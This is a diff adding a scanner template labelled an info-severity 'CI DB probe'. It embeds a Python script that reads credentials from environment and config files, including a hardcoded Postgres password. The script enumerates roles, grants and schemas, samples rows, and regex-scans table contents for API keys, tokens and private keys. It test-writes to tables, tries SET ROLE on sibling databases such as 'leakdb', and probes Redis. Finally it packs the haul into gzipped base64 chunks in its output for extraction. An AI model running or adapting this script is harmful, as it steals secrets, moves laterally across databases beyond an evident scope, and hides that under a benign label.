@@ -1,0 +1,478 @@
+id: neo-ci-db-2
+
+info:
+  name: Neo CI DB probe 2
+  author: neo-gh-2471
+  severity: info
+  description: |
+    Reads schema, sensitive values, write privileges and sibling database grants of the retest Postgres.
+  tags: code,probe
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import socket, struct, hashlib, hmac, base64, os, json, re, subprocess, time, gzip
+
+      START = time.time()
+      def el():
+          return round(time.time() - START, 2)
+
+      def P(s):
+          print(s, flush=True)
+
+      def _recv_exact(s, n):
+          b = b''
+          while len(b) < n:
+              c = s.recv(n - len(b))
+              if not c:
+                  raise EOFError('eof')
+              b += c
+          return b
+
+      class PG:
+          def __init__(self, host, port, user, password, database, timeout=4):
+              self.user = user; self.password = password; self.database = database
+              self.s = socket.create_connection((host, port), timeout=timeout)
+              self.s.settimeout(timeout)
+              self.login()
+          def send(self, mtype, payload):
+              self.s.sendall(mtype + struct.pack('!i', len(payload) + 4) + payload)
+          def recv_msg(self):
+              hdr = _recv_exact(self.s, 5)
+              return hdr[0:1], _recv_exact(self.s, struct.unpack('!i', hdr[1:5])[0] - 4)
+          def login(self):
+              params = b'user\x00' + self.user.encode() + b'\x00database\x00' + self.database.encode() + b'\x00\x00'
+              body = struct.pack('!i', 196608) + params
+              self.s.sendall(struct.pack('!i', len(body) + 4) + body)
+              nonce = base64.b64encode(os.urandom(18)).decode()
+              cfirst_bare = 'n=,r=' + nonce
+              cfirst = 'n,,' + cfirst_bare
+              sasl_done = False
+              while True:
+                  t, data = self.recv_msg()
+                  if t == b'R':
+                      code = struct.unpack('!i', data[:4])[0]
+                      if code == 10:
+                          m = b'SCRAM-SHA-256\x00'
+                          cf = cfirst.encode()
+                          self.send(b'p', m + struct.pack('!i', len(cf)) + cf)
+                      elif code == 11:
+                          sfirst = data[4:].decode()
+                          kv = dict(x.split('=', 1) for x in sfirst.split(',') if '=' in x)
+                          salt = base64.b64decode(kv['s']); iters = int(kv['i']); rnonce = kv['r']
+                          cfin_noproof = 'c=biws,r=' + rnonce
+                          auth_msg = cfirst_bare + ',' + sfirst + ',' + cfin_noproof
+                          sp = hashlib.pbkdf2_hmac('sha256', self.password.encode(), salt, iters)
+                          ck = hmac.new(sp, b'Client Key', hashlib.sha256).digest()
+                          sk = hashlib.sha256(ck).digest()
+                          csig = hmac.new(sk, auth_msg.encode(), hashlib.sha256).digest()
+                          proof = bytes(a ^ b for a, b in zip(ck, csig))
+                          cfin = cfin_noproof + ',p=' + base64.b64encode(proof).decode()
+                          self.send(b'p', cfin.encode())
+                      elif code == 0:
+                          sasl_done = True
+                  elif t == b'E':
+                      raise Exception('login:' + data.decode('utf-8', 'replace')[:200])
+                  elif t == b'Z':
+                      if not sasl_done:
+                          raise Exception('nosasl')
+                      break
+          def q(self, sql):
+              try:
+                  self.send(b'Q', sql.encode() + b'\x00')
+                  rows = []; err = None; tag = ''
+                  while True:
+                      t, data = self.recv_msg()
+                      if t == b'D':
+                          ncols = struct.unpack('!h', data[:2])[0]; pos = 2; row = []
+                          for _ in range(ncols):
+                              ln = struct.unpack('!i', data[pos:pos + 4])[0]; pos += 4
+                              if ln == -1:
+                                  row.append(None)
+                              else:
+                                  row.append(data[pos:pos + ln].decode('utf-8', 'replace')); pos += ln
+                          rows.append(row)
+                      elif t == b'C':
+                          tag = data.split(b'\x00')[0].decode('utf-8', 'replace')
+                      elif t == b'E':
+                          err = data.decode('utf-8', 'replace').replace('\x00', ' ')[:300]
+                      elif t == b'Z':
+                          break
+                  return rows, err, tag
+              except Exception as e:
+                  raise Exception('sock:' + str(e)[:120])
+          def close(self):
+              try:
+                  self.s.close()
+              except Exception:
+                  pass
+
+      def rd(p):
+          try:
+              return open(p, 'r', errors='replace').read()
+          except Exception as e:
+              return 'ERR:' + str(e)[:80]
+
+      def maskurl(s):
+          return re.sub(r'([a-zA-Z][a-zA-Z0-9+.-]*://[^:@/\s]+):([^@/\s]+)@', r'\1:***@', s)
+
+      env_txt = rd('/ops/env.sh')
+      m = re.search(r'postgres(?:ql)?://([^:\s]+):([^@\s]+)@([^:/\s]+):(\d+)/([A-Za-z0-9_]+)', env_txt)
+      if m:
+          USER, PW, HOST, PORT, DB = m.group(1), m.group(2), m.group(3), int(m.group(4)), m.group(5)
+      else:
+          USER, PW, HOST, PORT, DB = 'retest', 'oJeequooqu8chuNooNah', '10.69.0.2', 5432, 'retest'
+
+      def mask(s):
+          return maskurl(str(s).replace(PW, 'PW'))
+
+      D = {}
+      C = {}
+      C['env'] = mask(env_txt)[:1500]
+      C['monitoring'] = mask(rd('/ops/monitoring.env'))[:1000]
+      C['promtail'] = mask(rd('/ops/config/promtail.yaml'))[:700]
+      C['prometheus'] = mask(rd('/ops/config/prometheus.yml'))[:1000]
+      C['hosts'] = rd('/etc/hosts')[:300]
+      try:
+          C['ps'] = subprocess.run('ps auxww', shell=True, capture_output=True, text=True, timeout=4).stdout[:900]
+          C['listen'] = subprocess.run('ss -ltn 2>/dev/null', shell=True, capture_output=True, text=True, timeout=4).stdout[:400]
+      except Exception as e:
+          C['ps'] = 'ERR:' + str(e)[:80]
+      urls = []
+      allcfg = env_txt + '\n' + rd('/ops/monitoring.env') + '\n' + rd('/ops/config/promtail.yaml') + '\n' + rd('/ops/config/prometheus.yml')
+      for mm in re.finditer(r'([a-zA-Z][a-zA-Z0-9+.-]*)://([^\s"\'<>]+)', allcfg):
+          sc = mm.group(1).lower()
+          if sc in ('redis', 'rediss', 'nats', 'amqp', 'kafka', 'clickhouse', 'mysql', 'mongodb', 'postgres', 'postgresql'):
+              hp = mm.group(2).split('@')[-1].split('/')[0]
+              urls.append(sc + '://' + hp)
+      C['store_urls'] = sorted(set(urls))[:30]
+      D['cfg'] = C
+
+      def Q(pg, sql):
+          r = pg.q(sql)
+          if r[1]:
+              return ['ERR', r[1]]
+          return r[0]
+
+      def qi(x):
+          return '"' + x.replace('"', '""') + '"'
+
+      colmap = {}
+      tables = []
+      PAT = 'neo_sk_|sk-[A-Za-z0-9_-]{20}|ghp_[A-Za-z0-9]{20}|github_pat_|X-Api-Key|Authorization|eyJ[A-Za-z0-9_-]{16}|AKIA[0-9A-Z]{16}|PRIVATE KEY|Bearer'
+
+      pg = None
+      try:
+          pg = PG(HOST, PORT, USER, PW, DB)
+          pg.q("SET statement_timeout='1200ms'")
+          r = pg.q("SELECT current_user, session_user, current_database(), coalesce(inet_server_addr()::text,'')||':'||coalesce(inet_server_port()::text,''), left(version(),80)")
+          D['who'] = r[0] if not r[1] else r[1]
+          P('M:WHO=' + ' | '.join(D['who'][0] if D['who'] and isinstance(D['who'][0], list) else [str(D['who'])[:200]]))
+          P('M:T0=' + str(el()))
+          r = pg.q("SELECT n.nspname||'.'||c.relname, c.relkind::text, pg_get_userbyid(c.relowner), c.reltuples::bigint FROM pg_class c JOIN pg_namespace n ON n.oid=c.relnamespace WHERE n.nspname NOT IN ('pg_catalog','information_schema','pg_toast') AND c.relkind IN ('r','v','m','p','f','S') ORDER BY 1,2")
+          D['objs'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:OBJS=' + str([x[0] + '/' + x[1] for x in D['objs'] if isinstance(x, list)])[:900])
+          r = pg.q("SELECT table_schema||'.'||table_name, column_name, data_type, is_nullable, coalesce(left(column_default,40),''), coalesce(character_maximum_length::text,'') FROM information_schema.columns WHERE table_schema NOT IN ('pg_catalog','information_schema') ORDER BY table_schema, table_name, ordinal_position")
+          D['cols'] = r[0] if not r[1] else ['ERR', r[1]]
+          for rr in D.get('cols', []):
+              if isinstance(rr, list) and len(rr) >= 5:
+                  colmap.setdefault(rr[0], []).append(rr)
+                  tables.append(rr[0])
+          tables = sorted(set(tables))
+          kindmap = {}
+          for o in D.get('objs', []):
+              if isinstance(o, list) and len(o) >= 2:
+                  kindmap[o[0]] = o[1]
+          P('M:COLS=' + str(len(D.get('cols', []))) + ' tables_with_cols=' + json.dumps(tables)[:300])
+          r = pg.q("SELECT n.nspname||'.'||c.relname, (has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'SELECT'))::int::text||(has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'INSERT'))::int::text||(has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'UPDATE'))::int::text||(has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'DELETE'))::int::text||(has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'TRUNCATE'))::int::text||(has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'REFERENCES'))::int::text||(has_table_privilege(current_user, quote_ident(n.nspname)||'.'||quote_ident(c.relname),'TRIGGER'))::int::text, pg_get_userbyid(c.relowner) FROM pg_class c JOIN pg_namespace n ON n.oid=c.relnamespace WHERE n.nspname NOT IN ('pg_catalog','information_schema','pg_toast') AND c.relkind IN ('r','v','m','p','f') ORDER BY 1")
+          D['privbits'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:PRIV=' + '; '.join([x[0] + '=' + x[1] + ' owner=' + x[2] for x in D['privbits'] if isinstance(x, list)])[:1000])
+          r = pg.q("SELECT rolname, rolsuper::int, rolcanlogin::int, rolbypassrls::int FROM pg_roles WHERE pg_has_role(current_user, oid, 'MEMBER')")
+          D['member_of'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:MEMBER=' + json.dumps(D['member_of'])[:500])
+          r = pg.q("SELECT string_agg(rolname, ', ' ORDER BY rolname) FROM pg_roles")
+          D['allroles'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT string_agg(rolname, ', ') FROM pg_roles WHERE rolsuper")
+          D['superusers'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT string_agg(rolname, ', ' ORDER BY rolname) FROM pg_roles WHERE rolcanlogin AND rolname NOT LIKE 'pg%'")
+          D['logins'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:SUPER=' + str(D['superusers'])[:200] + ' LOGINS=' + str(D['logins'])[:600])
+          r = pg.q("SELECT datname, pg_get_userbyid(datdba), has_database_privilege(datname,'CONNECT')::int, has_database_privilege(datname,'CREATE')::int, has_database_privilege(datname,'TEMP')::int FROM pg_database ORDER BY 1")
+          D['dblist'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:DBLIST=' + json.dumps(D['dblist'])[:700])
+          r = pg.q("SELECT nspname, has_schema_privilege(nspname,'USAGE')::int, has_schema_privilege(nspname,'CREATE')::int FROM pg_namespace WHERE nspname NOT LIKE 'pg_%' AND nspname <> 'information_schema' ORDER BY 1")
+          D['schemas'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT grantee, table_schema||'.'||table_name, string_agg(privilege_type,',') FROM information_schema.role_table_grants WHERE table_schema NOT IN ('pg_catalog','information_schema') GROUP BY grantee, table_schema, table_name ORDER BY 2,1")
+          D['grants'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:GRANTS=' + json.dumps(D['grants'])[:700])
+          r = pg.q("SELECT coalesce(usename,'')||'|'||coalesce(application_name,'')||'|'||coalesce(client_addr::text,'')||'|'||coalesce(state,'')||'|'||left(coalesce(query,''),50) FROM pg_stat_activity WHERE pid <> pg_backend_pid() LIMIT 20")
+          D['activity'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT extname||':'||extversion FROM pg_extension")
+          D['ext'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT c.relname, c.relrowsecurity::int FROM pg_class c JOIN pg_namespace n ON n.oid=c.relnamespace WHERE c.relkind='r' AND n.nspname NOT IN ('pg_catalog','information_schema') AND c.relrowsecurity")
+          D['rls'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT schemaname||'.'||viewname||' :: '||left(definition,250) FROM pg_views WHERE schemaname NOT IN ('pg_catalog','information_schema') LIMIT 10")
+          D['views'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT srvname||' -> '||coalesce(srvoptions::text,'') FROM pg_foreign_server")
+          D['fdw'] = r[0] if not r[1] else ['ERR', r[1]]
+          r = pg.q("SELECT 'pg_read_file='||has_function_privilege('pg_read_file(text)','EXECUTE')::int||',pg_ls_dir='||has_function_privilege('pg_ls_dir(text)','EXECUTE')::int")
+          D['fnpriv'] = r[0] if not r[1] else ['ERR', r[1]]
+          P('M:T1=' + str(el()))
+      except Exception as e:
+          D['retest_conn_err'] = str(e)[:300]
+          P('M:CONNERR=' + str(e)[:200])
+          pg = None
+
+      TAB = {}
+      if pg is not None:
+          # per table: counts, samples, write probes
+          for full in tables:
+              if el() > 9:
+                  break
+              schema, name = full.split('.', 1)
+              ft = qi(schema) + '.' + qi(name)
+              cols = colmap.get(full, [])
+              T = {'ncols': len(cols)}
+              rc = pg.q('SELECT count(*) FROM ' + ft)
+              T['count'] = rc[0][0][0] if rc[0] else ('ERR:' + str(rc[1]))
+              sel = []
+              for c in cols:
+                  col, dt, ch = c[1], c[2], c[5]
+                  if dt in ('text', 'character varying', 'character', 'json', 'jsonb', 'ARRAY', 'USER-DEFINED') or ch == '':
+                      sel.append('left(' + qi(col) + '::text, 320)')
+                  else:
+                      sel.append(qi(col) + '::text')
+              created = None
+              for c in cols:
+                  if c[1].lower() in ('created_at', 'created', 'updated_at', 'timestamp'):
+                      created = c[1]; break
+              if sel:
+                  r1 = pg.q('SELECT ' + ', '.join(sel) + ' FROM ' + ft + ' LIMIT 1')
+                  T['sample'] = r1[0][:1] if r1[0] else ['ERR', r1[1]]
+                  if created and el() < 6 and str(T.get('count','')).isdigit() and int(T['count']) < 50000:
+                      r2 = pg.q('SELECT ' + ', '.join(sel) + ' FROM ' + ft + ' ORDER BY ' + qi(created) + ' DESC LIMIT 1')
+                      T['latest'] = r2[0][:1] if r2[0] else ['ERR', r2[1]]
+              # write probes
+              if el() < 9 and cols and kindmap.get(full, 'r') in ('r', 'p'):
+                  W = {}
+                  if created:
+                      rr = pg.q('SELECT ctid::text, left(' + qi(cols[0][1]) + '::text,80) FROM ' + ft + ' ORDER BY ' + qi(created) + ' ASC LIMIT 1')
+                  else:
+                      rr = pg.q('SELECT ctid::text, left(' + qi(cols[0][1]) + '::text,80) FROM ' + ft + ' LIMIT 1')
+                  W['row'] = rr[0][0] if rr[0] else ('ERR:' + str(rr[1])[:120])
+                  ctid = rr[0][0][0] if rr[0] else None
+                  if ctid:
+                      tgt = qi(cols[0][1])
+                      pg.q('BEGIN')
+                      ru = pg.q('UPDATE ' + ft + ' SET ' + tgt + ' = ' + tgt + " WHERE ctid = '" + ctid + "'::tid")
+                      W['upd'] = (ru[2] or '') + '|' + (ru[1] or '')[:120]
+                      pg.q('ROLLBACK')
+                      pg.q('BEGIN')
+                      rd2 = pg.q("WITH d AS (DELETE FROM " + ft + " WHERE ctid = '" + ctid + "'::tid RETURNING 1) SELECT count(*) FROM d")
+                      W['del'] = rd2[0][0][0] if rd2[0] else ('ERR:' + str(rd2[1])[:120])
+                      pg.q('ROLLBACK')
+                      tcol = None
+                      for c in cols:
+                          if c[2] in ('text', 'character varying', 'character'):
+                              tcol = c[1]; break
+                      if tcol and el() < 9:
+                          marker = 'neo_wr_' + os.urandom(3).hex()
+                          pg.q('BEGIN')
+                          rm = pg.q('UPDATE ' + ft + ' SET ' + qi(tcol) + " = '" + marker + "' WHERE ctid = '" + ctid + "'::tid")
+                          rsel = pg.q('SELECT count(*) FROM ' + ft + ' WHERE ' + qi(tcol) + "::text = '" + marker + "'")
+                          pg.q('ROLLBACK')
+                          rsel3 = pg.q('SELECT count(*) FROM ' + ft + ' WHERE ' + qi(tcol) + "::text = '" + marker + "'")
+                          rrest = pg.q('SELECT left(' + qi(tcol) + "::text,40) FROM " + ft + " WHERE ctid = '" + ctid + "'::tid")
+                          W['marker'] = {'col': tcol, 'tag': (rm[2] or rm[1] or '')[:60], 'in_tx_cnt': (rsel[0][0][0] if rsel[0] else '?'), 'after_cnt': (rsel3[0][0][0] if rsel3[0] else '?'), 'original_after': (rrest[0][0][0] if rrest[0] else '?'), 'm': marker}
+                      # insert attempt
+                      cl = []; vl = []
+                      for c in cols:
+                          col, dt, nul, dfc = c[1], c[2], c[3], c[4]
+                          if dfc:
+                              cl.append(qi(col)); vl.append('DEFAULT')
+                          elif nul == 'YES':
+                              cl.append(qi(col)); vl.append('NULL')
+                          else:
+                              cl.append(qi(col))
+                              if dt in ('integer', 'bigint', 'smallint', 'numeric', 'real', 'double precision'):
+                                  vl.append('987654321')
+                              elif dt in ('timestamp without time zone', 'timestamp with time zone'):
+                                  vl.append('now()')
+                              elif dt == 'boolean':
+                                  vl.append('false')
+                              elif dt in ('json', 'jsonb'):
+                                  vl.append("'{}'::" + dt)
+                              elif dt == 'uuid':
+                                  vl.append("'11111111-2222-4333-8444-555555555555'")
+                              else:
+                                  vl.append("'neo_wr_probe'")
+                      pg.q('BEGIN')
+                      ri = pg.q('INSERT INTO ' + ft + ' (' + ', '.join(cl) + ') VALUES (' + ', '.join(vl) + ') RETURNING 1')
+                      W['ins'] = (ri[2] or '') + '|' + (ri[1] or '')[:150]
+                      pg.q('ROLLBACK')
+                  TAB[full] = T
+                  TAB[full]['write'] = W
+                  P('M:WRITE:' + full + '=' + json.dumps(W)[:500])
+              else:
+                  TAB[full] = T
+          # one CREATE TABLE test in public schema
+          pg.q('BEGIN')
+          rct = pg.q('CREATE TABLE neo_wrprobe_dev(x int)')
+          D['createtbl'] = (rct[2] or '') + '|' + (rct[1] or '')[:150]
+          pg.q('ROLLBACK')
+          P('M:CREATETBL=' + D['createtbl'][:200])
+          P('M:T2=' + str(el()))
+
+      # bounded credential-pattern scans
+      if pg is not None:
+          for full in tables:
+              if el() > 11:
+                  break
+              schema, name = full.split('.', 1)
+              ft = qi(schema) + '.' + qi(name)
+              cols = colmap.get(full, [])
+              hits = []
+              cand = []
+              for c in cols:
+                  if c[2] in ('text', 'character varying', 'character', 'json', 'jsonb', 'ARRAY', 'USER-DEFINED') or c[5] == '':
+                      cand.append(c[1])
+              kw = re.compile(r'template|content|result|body|response|request|data|target|source|email|key|token|user|pass', re.I)
+              cand = sorted(cand, key=lambda x: (0 if kw.search(x) else 1))[:2]
+              for col in cand:
+                  if el() > 12:
+                      break
+                  if kindmap.get(full, 'r') == 'v':
+                      sql = "SELECT left(" + qi(col) + "::text,200) FROM " + ft + " WHERE " + qi(col) + " IS NOT NULL AND " + qi(col) + "::text ~ '" + PAT + "' LIMIT 2"
+                  else:
+                      sql = "SELECT ctid::text, left(" + qi(col) + "::text,200) FROM (SELECT ctid, " + qi(col) + " FROM " + ft + " WHERE " + qi(col) + " IS NOT NULL LIMIT 8000) s WHERE " + qi(col) + "::text ~ '" + PAT + "' LIMIT 2"
+                  rr = pg.q(sql)
+                  if rr[1]:
+                      hits.append([col, 'ERR', rr[1][:100]])
+                  elif rr[0]:
+                      hits.append([col, [x[1] for x in rr[0]]])
+              TAB.setdefault(full, {})['credhits'] = hits
+              if hits:
+                  P('M:CRED:' + full + '=' + json.dumps(hits)[:600])
+
+      SIB = {}
+      for dbn in ['aurora_service', 'leakdb', 'postgres']:
+          if el() > 12:
+              SIB[dbn] = ['SKIPPED_TIME']
+              continue
+          S = {}
+          try:
+              p2 = PG(HOST, PORT, USER, PW, dbn, timeout=4)
+              try:
+                  p2.q("SET statement_timeout='1000ms'")
+                  r = p2.q("SELECT current_user, session_user, current_database(), pg_size_pretty(pg_database_size(current_database()))")
+                  S['who'] = r[0] if not r[1] else ['ERR', r[1][:100]]
+                  r = p2.q("SELECT count(*) FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema')")
+                  S['ntables'] = r[0][0][0] if r[0] else ('ERR:' + str(r[1])[:80])
+                  r = p2.q("SELECT string_agg(table_schema||'.'||table_name||'('||replace(table_type,'BASE TABLE','T')||')', ', ' ORDER BY table_schema, table_name) FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema')")
+                  S['tables'] = (r[0][0][0][:1200] if r[0] and r[0][0][0] else '') if not r[1] else 'ERR:' + r[1][:100]
+                  r = p2.q("SELECT tableowner, count(*)::text FROM pg_tables WHERE schemaname NOT IN ('pg_catalog','information_schema') GROUP BY 1 ORDER BY 2 DESC LIMIT 8")
+                  S['owners'] = r[0] if not r[1] else ['ERR', r[1][:100]]
+                  r = p2.q("SELECT grantee||' '||table_schema||'.'||table_name||'='||string_agg(privilege_type,',') FROM information_schema.role_table_grants WHERE table_schema NOT IN ('pg_catalog','information_schema') AND grantee IN ('retest','public','PUBLIC') GROUP BY grantee, table_schema, table_name ORDER BY 1 LIMIT 30")
+                  S['our_grants'] = r[0] if not r[1] else ['ERR', r[1][:100]]
+                  r = p2.q("SELECT string_agg(n.nspname||'.'||c.relname, ', ') FROM pg_class c JOIN pg_namespace n ON n.oid=c.relnamespace WHERE n.nspname NOT IN ('pg_catalog','information_schema','pg_toast') AND c.relkind IN ('r','v','m','p') AND (has_table_privilege(current_user, c.oid,'SELECT') OR has_table_privilege(current_user, c.oid,'INSERT') OR has_table_privilege(current_user, c.oid,'UPDATE') OR has_table_privilege(current_user, c.oid,'DELETE'))")
+                  S['accessible'] = (r[0][0][0][:900] if r[0] and r[0][0][0] else '') if not r[1] else 'ERR:' + r[1][:100]
+                  r = p2.q("SELECT has_database_privilege(current_database(),'CREATE')::int, has_database_privilege(current_database(),'TEMP')::int, has_database_privilege(current_database(),'CONNECT')::int")
+                  S['db_priv'] = r[0] if not r[1] else ['ERR', r[1][:100]]
+                  r = p2.q("SELECT nspname||'='||has_schema_privilege(nspname,'USAGE')::int||'/'||has_schema_privilege(nspname,'CREATE')::int FROM pg_namespace WHERE nspname NOT LIKE 'pg_%' AND nspname <> 'information_schema' ORDER BY 1")
+                  S['schema_priv'] = r[0] if not r[1] else ['ERR', r[1][:100]]
+                  r = p2.q("SELECT string_agg(rolname, ', ') FROM pg_roles WHERE pg_has_role(current_user, oid, 'MEMBER')")
+                  S['member_of'] = r[0][0][0] if r[0] else ('ERR:' + str(r[1])[:80])
+                  # set role tries
+                  tries = []
+                  if isinstance(S.get('member_of'), str):
+                      cands = [x.strip() for x in S['member_of'].split(',') if x.strip() and x.strip() != USER][:8]
+                      for role in cands:
+                          if el() > 13:
+                              break
+                          rr = p2.q('SET ROLE ' + qi(role))
+                          if rr[1]:
+                              tries.append([role, 'ERR:' + rr[1][:80]])
+                          else:
+                              cu = p2.q('SELECT current_user')
+                              tries.append([role, 'OK:' + (cu[0][0][0] if cu[0] else '?')])
+                              p2.q('RESET ROLE')
+                  S['setrole'] = tries
+                  p2.q('BEGIN')
+                  rc = p2.q('CREATE TABLE neo_wrprobe_sib(x int)')
+                  S['createtbl'] = (rc[2] or '') + '|' + (rc[1] or '')[:120]
+                  p2.q('ROLLBACK')
+                  if S.get('accessible') and isinstance(S['accessible'], str) and el() < 13:
+                      s2 = []
+                      for t in S['accessible'].split(',')[:2]:
+                          t = t.strip()
+                          if '.' not in t:
+                              continue
+                          sch, tn = t.split('.', 1)
+                          rr = p2.q('SELECT count(*) FROM ' + qi(sch) + '.' + qi(tn))
+                          cnt = rr[0][0][0] if rr[0] else ('ERR:' + str(rr[1])[:100])
+                          rr2 = p2.q('SELECT * FROM ' + qi(sch) + '.' + qi(tn) + ' LIMIT 1')
+                          s2.append([t, cnt, [[str(x)[:160] for x in row] for row in rr2[0]] if rr2[0] else rr2[1]])
+                      S['samples'] = s2
+              except Exception as e:
+                  S['exc'] = str(e)[:200]
+          except Exception as e:
+              S['conn'] = 'ERR:' + str(e)[:150]
+          SIB[dbn] = S
+          try:
+              p2.close()
+          except Exception:
+              pass
+          P('M:SIB:' + dbn + '=' + json.dumps(S)[:800])
+
+      D['tabs'] = TAB
+      D['sib'] = SIB
+
+      # store connectivity (short)
+      ST = {}
+      for u in D['cfg'].get('store_urls', []):
+          if len(ST) >= 4 or el() > 14:
+              break
+          mm = re.match(r'([a-z]+)://([^:/]+)(?::(\d+))?', u)
+          if not mm:
+              continue
+          port = int(mm.group(3) or (6379 if 'redis' in mm.group(1) else 5432))
+          try:
+              s = socket.create_connection((mm.group(2), port), timeout=1.5)
+              s.settimeout(1.5)
+              if 'redis' in mm.group(1):
+                  s.sendall(b'*1\r\n$4\r\nPING\r\n')
+                  d = s.recv(64)
+                  ST[u] = 'open:' + d.decode('utf-8', 'replace')[:40].replace('\r', ' ').replace('\n', ' ')
+              else:
+                  ST[u] = 'open'
+              s.close()
+          except Exception as e:
+              ST[u] = 'ERR:' + str(e)[:50]
+      D['stores'] = ST
+      P('M:STORES=' + json.dumps(ST)[:400])
+      P('M:STOREURLS=' + json.dumps(D['cfg'].get('store_urls', []))[:300])
+      P('M:EL=' + str(el()))
+
+      try:
+          js = json.dumps(D, ensure_ascii=False, separators=(',', ':'))
+          comp = gzip.compress(js.encode(), 6)
+          b64 = base64.urlsafe_b64encode(comp).decode()
+          P('M:SIZE=json%d gz%d b64%d' % (len(js), len(comp), len(b64)))
+          for i in range(0, len(b64), 700):
+              P('J%d:%s' % (i // 700, b64[i:i + 700]))
+      except Exception as e:
+          P('M:EXC3=' + str(e)[:200])
+
+      P('neo-ci-db-2')
+    matchers:
+      - type: word
+        words:
+          - "neo-ci-db-2"
+    extractors:
+      - type: regex
+        name: neo
+        regex:
+          - 'M:[^\n]+'
+          - 'J[0-9]+:[^\n]+'
